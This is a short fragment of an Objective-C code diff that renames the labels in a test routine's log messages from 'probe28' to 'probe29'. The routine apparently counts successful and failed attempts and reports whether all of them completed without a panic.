+            [[ProbeLog shared] log:@"probe29: B%d FINAL burst joined ok=%ld fail=%ld next=%ld close_ms=%.2f t=%.3f",
                 attempt, (long)atomic_load(&g_p28_ok), (long)atomic_load(&g_p28_fail), (long)atomic_load(&g_p28_next),
                 (t_close1 - t_close0) * 1000.0, vnl_now() - ta];
             return;
         }
     }
 
-    [[ProbeLog shared] log:@"probe28: all attempts completed without panic"];
+    [[ProbeLog shared] log:@"probe29: all attempts completed without panic"];
 }
